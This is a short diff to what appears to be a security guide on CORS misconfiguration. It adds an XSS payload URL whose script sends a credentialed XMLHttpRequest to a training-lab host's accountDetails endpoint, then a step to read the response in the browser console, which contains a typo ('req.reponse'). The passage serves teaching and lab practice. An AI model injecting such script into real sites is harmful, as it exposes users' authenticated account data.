@@ -136,6 +136,14 @@ again.
 https://trusted-origin.example.com/?xss=<script>CORS-ATTACK-PAYLOAD</script>
 ```
 
+Sometimes, the payloads does not pop up via XSS. You should also get the response from the console.
+
+https://trusted-origin.example.com/?xss=<script>var req = new XMLHttpRequest(); req.open('get','https://acb01fc81f8f9958806a0dee004900a5.web-security-academy.net/accountDetails',true); req.withCredentials = true; req.send();</script>
+
+Go to Console and ask for:
+
+`req.reponse`
+
 ### Vulnerable Example: Wildcard Origin `*` without Credentials
 
 If the server responds with a wildcard origin `*`, the browser does never send
